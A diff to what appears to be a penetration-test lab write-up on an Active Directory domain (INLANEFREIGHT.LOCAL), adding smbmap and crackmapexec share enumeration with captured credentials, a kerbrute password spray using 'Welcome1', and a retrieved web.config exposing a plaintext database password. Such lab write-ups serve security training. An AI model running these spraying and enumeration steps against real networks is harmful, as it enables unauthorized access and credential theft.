@@ -386,6 +386,55 @@ Nmap done: 1 IP address (1 host up) scanned in 26.15 seconds
 └──╼ $                                                         
 ```
 
+Shares enum:
+
+```
+smbmap -u ab920 -p weasal -H 172.16.7.3 -R "Department Shares"
+[+] IP: 172.16.7.3:445  Name: inlanefreight.local                               
+        Disk                                                    Permissions     Comment
+        ----                                                    -----------     -------
+        Department Shares                                       READ ONLY
+        .\Department Shares\*
+        dr--r--r--                0 Fri Apr  1 11:04:17 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:17 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:51 2022    Accounting
+        dr--r--r--                0 Fri Apr  1 11:04:46 2022    Executives
+        dr--r--r--                0 Fri Apr  1 11:04:41 2022    Finance
+        dr--r--r--                0 Fri Apr  1 11:04:25 2022    HR
+        dr--r--r--                0 Fri Apr  1 11:04:19 2022    IT
+        dr--r--r--                0 Fri Apr  1 11:04:35 2022    Marketing
+        dr--r--r--                0 Fri Apr  1 11:04:30 2022    R&D
+        .\Department Shares\Accounting\*
+        dr--r--r--                0 Fri Apr  1 11:04:51 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:51 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:54 2022    Public
+        .\Department Shares\Executives\*
+        dr--r--r--                0 Fri Apr  1 11:04:46 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:46 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:49 2022    Public
+        .\Department Shares\Finance\*
+        dr--r--r--                0 Fri Apr  1 11:04:41 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:41 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:43 2022    Public
+        .\Department Shares\HR\*
+        dr--r--r--                0 Fri Apr  1 11:04:25 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:25 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:27 2022    Public
+        .\Department Shares\IT\*
+        dr--r--r--                0 Fri Apr  1 11:04:19 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:19 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:22 2022    Public
+        .\Department Shares\Marketing\*
+        dr--r--r--                0 Fri Apr  1 11:04:35 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:35 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:38 2022    Public
+        .\Department Shares\R&D\*
+        dr--r--r--                0 Fri Apr  1 11:04:30 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:30 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:33 2022    Public
+
+```
+
 Users enumeration
 
 ```
@@ -401,6 +450,8 @@ SMB         172.16.7.3      445    DC01             INLANEFREIGHT.LOCAL\Guest   
 ```
 grep -oP 'INLANEFREIGHT\.LOCAL\\\K\S+' usernames.txt > usernames2.txt
 ```
+
+password spraying the users with a common password:
 
 ```
 kerbrute passwordspray -d INLANEFREIGHT.LOCAL --dc 172.16.7.3 usernames2.txt Welcome1
@@ -420,6 +471,8 @@ Version: dev (9cfb81e) - 11/30/26 - Ronnie Flathers @ropnop
 2026/11/30 08:31:26 >  Done! Tested 2902 logins (1 successes) in 13.672 seconds
 ```
 
+Shares enumeration:
+
 ```
 crackmapexec smb 172.16.7.3 -u br086 -p Welcome1 --shares                                                                                                                                                                             
 SMB         172.16.7.3      445    DC01             [*] Windows 10.0 Build 17763 x64 (name:DC01) (domain:INLANEFREIGHT.LOCAL) (signing:True) (SMBv1:False)
@@ -436,6 +489,7 @@ SMB         172.16.7.3      445    DC01             SYSVOL          READ        
 
 ```
 
+Reading the 
 ```
 smbmap -u br086 -p Welcome1 -H 172.16.7.3 -R "Department Shares"                                                                                                                                                                      
 [+] IP: 172.16.7.3:445  Name: inlanefreight.local                               
@@ -521,5 +575,38 @@ smb: \it\private\> cd development
 smb: \it\private\development\> get web.config
 getting file \it\private\development\web.config of size 1203 as web.config (167.8 KiloBytes/sec) (average 167.8 KiloBytes/sec)
 smb: \it\private\development\> 
+
+```
+
+```
+cat web.config
+<?xml version="1.0" encoding="utf-8"?>
+
+<configuration> 
+    <system.web>
+       <membership>
+           <providers>
+               <add name="WebAdminMembershipProvider" type="System.Web.Administration.WebAdminMembershipProvider" />
+           </providers>
+       </membership>
+       <httpModules>
+              <add name="WebAdminModule" type="System.Web.Administration.WebAdminModule"/>
+        </httpModules>
+        <authentication mode="Windows"/>
+        <authorization>
+              <allow users="netdb"/>
+        </authorization>
+        <identity impersonate="true"/>
+       <trust level="Full"/>
+       <pages validateRequest="true"/>
+       <globalization uiCulture="auto:en-US" />
+           <masterDataServices>  
+            <add key="ConnectionString" value="server=Environment.GetEnvironmentVariable("computername")+'\SQLEXPRESS;database=master;Integrated Security=SSPI;Pooling=true"/> 
+       </masterDataServices>  
+       <connectionStrings>
+           <add name="ConString" connectionString="Environment.GetEnvironmentVariable("computername")+'\SQLEXPRESS';Initial Catalog=Northwind;User ID=netdb;Password=D@ta_bAse_adm1n!"/>
+       </connectionStrings>
+  </system.web>
+</configuration>
 
 ```
